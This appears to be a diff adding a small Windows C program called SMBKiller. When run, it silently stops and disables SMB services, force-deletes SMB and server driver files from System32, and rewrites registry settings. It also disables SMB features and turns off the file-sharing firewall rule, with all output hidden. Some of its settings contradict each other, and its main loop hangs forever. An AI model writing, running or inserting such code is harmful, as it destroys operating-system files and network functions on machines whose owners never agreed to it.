@@ -1,0 +1,31 @@
+#include <windows.h>
+DWORD WINAPI SMBKiller(LPVOID lpParam){
+    system("net stop SmbServer > nul 2>&1");
+    system("net stop SmbDirect > nul 2>&1");
+    system("sc config SmbServer start= disabled > nul 2>&1");
+    system("sc config SmbDirect start= disabled > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\smb.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\smb10.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\smb20.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\smb30.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\srv.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\srv2.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\srvnet.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\mrxsmb.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\mrxsmb20.sys > nul 2>&1");
+    HKEY hKey; DWORD val;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SYSTEM\\CurrentControlSet\\Services\\LanmanServer\\Parameters",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    val=1;RegSetValueExA(hKey,"SMB1",0,REG_DWORD,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"EnableSMB2Protocol",0,REG_DWORD,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"EnableSMB3Protocol",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);
+    system("dism /online /disable-feature /featurename:SMB1Protocol /quiet /norestart > nul 2>&1");
+    system("sc config mrxsmb start= disabled > nul 2>&1");
+    system("sc config mrxsmb20 start= disabled > nul 2>&1");
+    system("sc config srv start= disabled > nul 2>&1");
+    system("sc config srv2 start= disabled > nul 2>&1");
+    system("sc config srvnet start= disabled > nul 2>&1");
+    system("reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\LanmanServer\\Parameters\" /v Smb2Enabled /t REG_DWORD /d 0 /f > nul 2>&1");
+    system("reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\LanmanWorkstation\\Parameters\" /v RequireSecuritySignature /t REG_DWORD /d 1 /f > nul 2>&1");
+    system("netsh advfirewall firewall set rule group=\"file and printer sharing\" new enable=No > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,SMBKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
